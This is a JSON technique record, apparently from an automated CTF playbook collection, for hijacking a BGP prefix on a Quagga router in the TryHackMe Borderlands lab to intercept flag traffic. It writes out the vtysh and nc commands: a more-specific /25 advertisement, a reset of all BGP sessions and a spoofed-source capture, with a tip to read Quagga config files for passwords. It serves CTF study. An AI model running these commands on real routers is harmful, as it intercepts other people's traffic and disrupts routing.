@@ -1,0 +1,357 @@
+{
+  "schema_version": "1.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [],
+    "artifacts": [],
+    "confidence": ""
+  },
+  "failure_modes": [],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 0,
+    "max_minutes": 0,
+    "notes": ""
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [
+    "missing_required_evidence",
+    "missing_estimated_time"
+  ],
+  "id": "quagga-bgp-hijack-prefix-interception",
+  "technique_id": "TECH-8C94C9159DD5B3A3",
+  "name": "Quagga BGP prefix hijack for traffic interception",
+  "category": "misc",
+  "schema_category": "",
+  "subcategory": "bgp_hijacking",
+  "platform": "Linux router running Quagga/zebra/bgpd with a routed lab network",
+  "difficulty": "hard",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Quagga",
+    "zebra",
+    "bgpd",
+    "BGP",
+    "Linux routing"
+  ],
+  "description": "A Quagga router can be configured to originate a more-specific prefix for a victim subnet and attract traffic that would normally go to another router. Add the target IP and prefix to an interface with zebra, advertise the prefix in bgpd, reset BGP sessions, and capture the redirected UDP/TCP traffic with nc or tcpdump. A /25 is more specific than a /24 and is therefore preferred.",
+  "concept": "Hijack a routed prefix to receive traffic intended for a flag client/server and capture the flag.",
+  "objective": "Hijack a routed prefix to receive traffic intended for a flag client/server and capture the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Quagga CLI on TCP 2601 (zebra) and 2605 (bgpd).",
+    "show ip bgp shows the target prefix learned from multiple neighbors.",
+    "Router has multiple interfaces and a BGP AS.",
+    "Flag client/server traffic uses known UDP/TCP ports."
+  ],
+  "flag_method": {
+    "method": "Capture the redirected UDP/TCP payloads with nc or tcpdump.",
+    "location": "UDP listener on the victim IP and TCP response from the flag server.",
+    "format": "PREFIX{placeholder_body}"
+  },
+  "lessons_learned": [
+    "A more-specific prefix (/25) wins over a broader /24 in BGP path selection.",
+    "The victim IP must be assigned locally or the kernel will not deliver the redirected packets.",
+    "Reset BGP sessions after changing the originated prefix.",
+    "Keep the source IP of the TCP client set to the hijacked client address."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-12-03"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "tested",
+    "tested": true,
+    "notes": "Validated on TryHackMe Borderlands: configured zebra/bgpd on router1 with the victim /32 and /25, reset BGP, and captured both UDP and TCP flags with nc.",
+    "evidence": "show ip route contained the connected /25; UDP listener received the flag from the server; TCP client received the flag.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-03T15:03:23.907255+00:00"
+  },
+  "validation_status": "partially_verified",
+  "validation_notes": "Validated on TryHackMe Borderlands: configured zebra/bgpd on router1 with the victim /32 and /25, reset BGP, and captured both UDP and TCP flags with nc. show ip route contained the connected /25; UDP listener received the flag from the server; TCP client received the flag.",
+  "when": {
+    "signals": [
+      "Quagga login banner",
+      "show ip bgp",
+      "multiple BGP peers",
+      "routed lab with flag client/server"
+    ],
+    "services": [
+      "bgp",
+      "zebra"
+    ],
+    "os": "linux",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "access-cli",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Access the Quagga CLIs",
+      "action": "Connect to zebra (2601) and bgpd (2605), supply the configured password, and enable privileged mode. Use terminal length 0 to avoid paging.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "nc ROUTER 2601",
+      "commands": [
+        {
+          "shell": "nc ROUTER 2601",
+          "description": "",
+          "expected": "zebra> prompt; enable moves to zebra#."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "zebra> prompt; enable moves to zebra#.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use vtysh from a shell if available; read /etc/quagga/*.conf for passwords.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "add-address",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Add the victim IP and a more-specific prefix",
+      "action": "In zebra, add the target client IP as a /32 and the target subnet as a more-specific prefix on the interface facing the other routers. This makes the router a legitimate next hop for the hijacked address.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "vtysh -c 'configure terminal' -c 'interface eth0' -c 'ip address VICTIM_IP/32' -c 'ip address VICTIM_SUBNET/25'",
+      "commands": [
+        {
+          "shell": "vtysh -c 'configure terminal' -c 'interface eth0' -c 'ip address VICTIM_IP/32' -c 'ip address VICTIM_SUBNET/25'",
+          "description": "",
+          "expected": "show ip route shows the connected /32 and /25."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "show ip route shows the connected /32 and /25.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use ip addr add if vtysh is unavailable; ensure the prefix is in the RIB.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "advertise",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Originate the prefix in BGP",
+      "action": "In bgpd, remove broader /24 networks if present and originate the /25. Reset sessions so peers install the more-specific route.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "vtysh -c 'configure terminal' -c 'router bgp ASN' -c 'network VICTIM_SUBNET/25' -c 'end' -c 'clear ip bgp *'",
+      "commands": [
+        {
+          "shell": "vtysh -c 'configure terminal' -c 'router bgp ASN' -c 'network VICTIM_SUBNET/25' -c 'end' -c 'clear ip bgp *'",
+          "description": "",
+          "expected": "show ip bgp shows the /25 as locally originated; peers receive it."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "show ip bgp shows the /25 as locally originated; peers receive it.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use redistribute connected; verify the exact prefix exists in the RIB.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "capture",
+      "order": 4,
+      "phase": "post_exploitation",
+      "title": "Capture the redirected UDP/TCP flag",
+      "action": "Listen on the victim UDP port and connect to the server TCP port with the victim source IP. The hijacked return path brings the responses to the router.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "(timeout 25 nc -luvnp 4444 &) ; timeout 12 nc -s VICTIM_IP SERVER_IP 5555",
+      "commands": [
+        {
+          "shell": "(timeout 25 nc -luvnp 4444 &) ; timeout 12 nc -s VICTIM_IP SERVER_IP 5555",
+          "description": "",
+          "expected": "The UDP listener and TCP client print the flag; a trailing decoy may follow."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The UDP listener and TCP client print the flag; a trailing decoy may follow.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Run tcpdump -i any -A to see the raw packets; adjust the prefix length or source IP.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "access-cli",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Access the Quagga CLIs",
+      "action": "Connect to zebra (2601) and bgpd (2605), supply the configured password, and enable privileged mode. Use terminal length 0 to avoid paging.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "nc ROUTER 2601",
+      "commands": [
+        {
+          "shell": "nc ROUTER 2601",
+          "description": "",
+          "expected": "zebra> prompt; enable moves to zebra#."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "zebra> prompt; enable moves to zebra#.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use vtysh from a shell if available; read /etc/quagga/*.conf for passwords.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "add-address",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Add the victim IP and a more-specific prefix",
+      "action": "In zebra, add the target client IP as a /32 and the target subnet as a more-specific prefix on the interface facing the other routers. This makes the router a legitimate next hop for the hijacked address.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "vtysh -c 'configure terminal' -c 'interface eth0' -c 'ip address VICTIM_IP/32' -c 'ip address VICTIM_SUBNET/25'",
+      "commands": [
+        {
+          "shell": "vtysh -c 'configure terminal' -c 'interface eth0' -c 'ip address VICTIM_IP/32' -c 'ip address VICTIM_SUBNET/25'",
+          "description": "",
+          "expected": "show ip route shows the connected /32 and /25."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "show ip route shows the connected /32 and /25.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use ip addr add if vtysh is unavailable; ensure the prefix is in the RIB.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "advertise",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Originate the prefix in BGP",
+      "action": "In bgpd, remove broader /24 networks if present and originate the /25. Reset sessions so peers install the more-specific route.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "vtysh -c 'configure terminal' -c 'router bgp ASN' -c 'network VICTIM_SUBNET/25' -c 'end' -c 'clear ip bgp *'",
+      "commands": [
+        {
+          "shell": "vtysh -c 'configure terminal' -c 'router bgp ASN' -c 'network VICTIM_SUBNET/25' -c 'end' -c 'clear ip bgp *'",
+          "description": "",
+          "expected": "show ip bgp shows the /25 as locally originated; peers receive it."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "show ip bgp shows the /25 as locally originated; peers receive it.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use redistribute connected; verify the exact prefix exists in the RIB.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "capture",
+      "order": 4,
+      "phase": "post_exploitation",
+      "title": "Capture the redirected UDP/TCP flag",
+      "action": "Listen on the victim UDP port and connect to the server TCP port with the victim source IP. The hijacked return path brings the responses to the router.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "(timeout 25 nc -luvnp 4444 &) ; timeout 12 nc -s VICTIM_IP SERVER_IP 5555",
+      "commands": [
+        {
+          "shell": "(timeout 25 nc -luvnp 4444 &) ; timeout 12 nc -s VICTIM_IP SERVER_IP 5555",
+          "description": "",
+          "expected": "The UDP listener and TCP client print the flag; a trailing decoy may follow."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The UDP listener and TCP client print the flag; a trailing decoy may follow.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Run tcpdump -i any -A to see the raw packets; adjust the prefix length or source IP.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "vtysh",
+    "nc",
+    "tcpdump",
+    "python3"
+  ],
+  "playbook_type": "technique",
+  "success_count": 2,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-03T15:03:23.907626+00:00",
+  "updated_at": "2026-12-03T15:03:23.943069+00:00"
+}
